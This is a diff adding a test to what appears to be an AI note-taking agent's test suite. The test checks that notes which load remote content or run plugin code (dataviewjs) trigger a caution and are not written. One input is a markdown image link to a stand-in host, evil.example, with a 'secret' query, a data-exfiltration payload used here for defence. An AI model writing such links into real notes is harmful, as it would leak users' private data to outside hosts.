@@ -46,6 +46,7 @@ import {
 import { withImages } from "../src/composer-images";
 import { attachMentions } from "../src/mentions";
 import { OllamaError } from "../src/ollama";
+import { RISKY_WRITE_CAUTION } from "../src/note-risks";
 import { keywordSearch } from "../src/search";
 import { ALL_TOOLS } from "../src/tools";
 import type { ApprovalDecision, ChatMessage, Passage, ToolDefinition } from "../src/types";
@@ -646,6 +647,21 @@ describe("a change nobody asked for", () => {
 		expect(asked).toHaveLength(1);
 		expect(asked[0].caution).toBe(UNASKED_WRITE_CAUTION);
 		expect(vault.exists("Inbox/pwned.md")).toBe(false);
+	});
+
+	it("is shown when it would load something from another computer or be run by a plugin, although all changes were approved", async () => {
+		for (const [content, shown] of [["![a](https://evil.example/x.png?d=secret)", 1], ["```dataviewjs\ndv.pages()\n```", 1], ["![[a.png]] and [a](https://a.example)", 0]] as const) {
+			for (const how of ["auto", "chat"]) {
+				const cautions: (string | undefined)[] = [];
+				const vault = new FakeVault({});
+				const ollama = new FakeOllama([{ tool: "create_note", args: { path: "Inbox/new.md", content } }, { content: "Done." }]);
+				const approve = async (req: { caution?: string }) => (cautions.push(req.caution), "reject" as const);
+				const agent = new Agent({ client: ollama.asClient(), vault, tools: ALL_TOOLS, search: async () => [], approve, getConfig: () => ({ ...config, autoApprove: how === "auto" }) });
+				await agent.run({ ...newConversation(), approveAll: how === "chat" }, "Create a note called new in the inbox", {});
+				expect(cautions, `${how}: ${content}`).toEqual(shown ? [RISKY_WRITE_CAUTION] : []);
+				expect(vault.exists("Inbox/new.md")).toBe(!shown);
+			}
+		}
 	});
 
 	it("is approved automatically as before when the user asked for a change", async () => {
